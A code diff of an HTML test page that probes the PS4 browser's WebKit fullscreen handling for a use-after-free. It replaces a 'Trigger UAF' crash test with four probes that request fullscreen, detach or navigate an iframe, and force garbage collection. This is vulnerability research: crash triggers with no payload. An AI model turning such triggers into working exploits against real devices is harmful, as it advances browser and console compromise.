@@ -2,73 +2,239 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>PS4 633fbf1 Adapted Crash Test</title>
+<title>PS4 FullscreenManager Observations (633fbf1)</title>
 </head>
 <body>
-<button onclick="triggerUAF()">Trigger UAF</button><br><br>
-<iframe id="target_frame" width="100" height="100"></iframe>
+<p>FullscreenManager lifecycle probes (no style)</p>
+<div>
+  <button id="b1">1: Catch -> Cancel/Req + GC</button>
+  <button id="b2">2: Double requestFullscreen</button>
+  <button id="b3">3: Req -> exitFullscreen + GC</button>
+  <button id="b4">4: Req -> iframe nav + GC</button>
+</div>
 <pre id="out"></pre>
 <script>
-function log(msg) {
+(function () {
   var out = document.getElementById("out");
-  out.textContent += msg + "\n";
-}
 
-function gc() {
-  function gcRec(n) {
-    if (n < 1)
-      return {};
-    var temp = { i: "ab" + i + (i / 100000) };
-    temp += "foo";
-    gcRec(n - 1);
-  }
-  for (var i = 0; i < 10000; i++)
-    gcRec(10);
-}
-
-function triggerUAF() {
-  var out = document.getElementById("out");
-  out.textContent = "";
-
-  var frame = document.getElementById("target_frame");
-  if (!frame) return;
-
-  var contentDocument = frame.contentDocument;
-  var targetEl = contentDocument && contentDocument.body
-    ? contentDocument.body.appendChild(contentDocument.createElement("div"))
-    : frame;
-
-  try {
-    var p = targetEl.requestFullscreen();
-    if (p && typeof p.catch === "function") {
-      p.catch(function (err) {
-        log("rejected: " + (err && err.name ? err.name : err));
-      });
-    }
-  } catch (e) {
-    log("threw: " + e);
+  function log(msg) {
+    out.textContent += msg + "\n";
   }
 
-  setTimeout(function () {
-    if (frame && frame.parentNode) {
-      frame.parentNode.removeChild(frame);
+  function gc() {
+    function gcRec(n, k) {
+      if (n < 1)
+        return {};
+      var temp = { i: "ab" + k + (k / 100000) };
+      temp += "foo";
+      gcRec(n - 1, k);
     }
+    for (var i = 0; i < 8000; i++)
+      gcRec(10, i);
+  }
+
+  function createFrameAndDiv() {
+    var frame = document.createElement("iframe");
+    frame.width = "100";
+    frame.height = "100";
+    document.body.appendChild(frame);
+    var doc = frame.contentDocument;
+    var div = (doc && doc.body) ? doc.body.appendChild(doc.createElement("div")) : null;
+    return { frame: frame, doc: doc, div: div };
+  }
+
+  function detachFrame(ctx) {
+    if (ctx.frame && ctx.frame.parentNode)
+      ctx.frame.parentNode.removeChild(ctx.frame);
+  }
+
+  // 1: Encadear .catch() disparando cancelamento / novo request + gc() apos remocao
+  function testCatchChain() {
+    out.textContent = "";
+    var ctx = createFrameAndDiv();
+    var target = ctx.div || ctx.frame;
+    var docRef = ctx.doc;
+
     try {
-      if (contentDocument && typeof contentDocument.webkitCancelFullScreen === "function") {
-        contentDocument.webkitCancelFullScreen();
+      var p = target.requestFullscreen();
+      if (p && typeof p.catch === "function") {
+        p.catch(function (err) {
+          log("b1 catch: " + (err && err.name ? err.name : err));
+          try {
+            if (docRef && typeof docRef.webkitCancelFullScreen === "function")
+              docRef.webkitCancelFullScreen();
+          } catch (eCancel) {
+            log("b1 cancel err: " + eCancel);
+          }
+          try {
+            if (target && typeof target.requestFullscreen === "function") {
+              var p2 = target.requestFullscreen();
+              if (p2 && typeof p2.catch === "function") {
+                p2.catch(function (err2) {
+                  log("b1 catch2: " + (err2 && err2.name ? err2.name : err2));
+                });
+              }
+            }
+          } catch (eReq2) {
+            log("b1 req2 err: " + eReq2);
+          }
+          docRef = null;
+          target = null;
+          gc();
+          log("b1 gc done");
+        });
       }
-    } catch (e2) {
-      log("cancel threw: " + e2);
+    } catch (e) {
+      log("b1 throw: " + e);
     }
-gc();
-    frame = null;
-    targetEl = null;
-    contentDocument = null;
+
+    detachFrame(ctx);
+    ctx.frame = null;
+    ctx.doc = null;
+    ctx.div = null;
+
+    setTimeout(function () {
+      log("b1 tick0 done");
+    }, 0);
+  }
+
+  // 2: Dois requestFullscreen() seguidos no mesmo contexto antes de remover e rodar gc()
+  function testDoubleRequest() {
+    out.textContent = "";
+    var ctx = createFrameAndDiv();
+    var target = ctx.div || ctx.frame;
+
+    function callReq(tag) {
+      try {
+        var p = target.requestFullscreen();
+        log("b2 " + tag + " called");
+        if (p && typeof p.catch === "function") {
+          p.catch(function (err) {
+            log("b2 " + tag + " catch: " + (err && err.name ? err.name : err));
+          });
+        }
+      } catch (e) {
+        log("b2 " + tag + " throw: " + e);
+      }
+    }
+
+    callReq("r1");
+    callReq("r2");
+
+    detachFrame(ctx);
+    target = null;
+    ctx.frame = null;
+    ctx.doc = null;
+    ctx.div = null;
 
     gc();
-    log("gc finished");
-  }, 0);
-}
+    log("b2 gc done");
+
+    setTimeout(function () {
+      log("b2 tick0 done");
+    }, 0);
+  }
+
+  // 3: requestFullscreen() + exitFullscreen() / webkitCancelFullScreen() apos remover iframe + gc()
+  function testExitFullscreen() {
+    out.textContent = "";
+    var ctx = createFrameAndDiv();
+    var target = ctx.div || ctx.frame;
+    var docRef = ctx.doc;
+
+    try {
+      var p = target.requestFullscreen();
+      if (p && typeof p.catch === "function") {
+        p.catch(function (err) {
+          log("b3 req catch: " + (err && err.name ? err.name : err));
+        });
+      }
+    } catch (e) {
+      log("b3 req throw: " + e);
+    }
+
+    detachFrame(ctx);
+    target = null;
+    ctx.frame = null;
+    ctx.doc = null;
+    ctx.div = null;
+
+    setTimeout(function () {
+      try {
+        if (docRef && typeof docRef.exitFullscreen === "function") {
+          var pe = docRef.exitFullscreen();
+          log("b3 exitFullscreen called");
+          if (pe && typeof pe.catch === "function") {
+            pe.catch(function (errE) {
+              log("b3 exit catch: " + (errE && errE.name ? errE.name : errE));
+            });
+          }
+        }
+      } catch (eExit) {
+        log("b3 exit throw: " + eExit);
+      }
+
+      try {
+        if (docRef && typeof docRef.webkitCancelFullScreen === "function") {
+          docRef.webkitCancelFullScreen();
+          log("b3 webkitCancelFullScreen called");
+        }
+      } catch (eCanc) {
+        log("b3 cancel throw: " + eCanc);
+      }
+
+      docRef = null;
+      gc();
+      log("b3 gc done");
+    }, 0);
+  }
+
+  // 4: requestFullscreen() + navegacao do iframe + remocao + gc()
+  function testIframeNavigation() {
+    out.textContent = "";
+    var ctx = createFrameAndDiv();
+    var target = ctx.div || ctx.frame;
+
+    try {
+      var p = target.requestFullscreen();
+      if (p && typeof p.catch === "function") {
+        p.catch(function (err) {
+          log("b4 catch: " + (err && err.name ? err.name : err));
+        });
+      }
+    } catch (e) {
+      log("b4 throw: " + e);
+    }
+
+    try {
+      if (ctx.frame && ctx.frame.contentWindow)
+        ctx.frame.contentWindow.location.replace("about:blank");
+      else if (ctx.frame)
+        ctx.frame.src = "about:blank";
+      log("b4 nav triggered");
+    } catch (eNav) {
+      log("b4 nav throw: " + eNav);
+    }
+
+    detachFrame(ctx);
+    target = null;
+    ctx.frame = null;
+    ctx.doc = null;
+    ctx.div = null;
+
+    gc();
+    log("b4 gc done");
+
+    setTimeout(function () {
+      log("b4 tick0 done");
+    }, 0);
+  }
+
+  document.getElementById("b1").addEventListener("click", testCatchChain);
+  document.getElementById("b2").addEventListener("click", testDoubleRequest);
+  document.getElementById("b3").addEventListener("click", testExitFullscreen);
+  document.getElementById("b4").addEventListener("click", testIframeNavigation);
+})();
 </script>
 </body>
 </html>
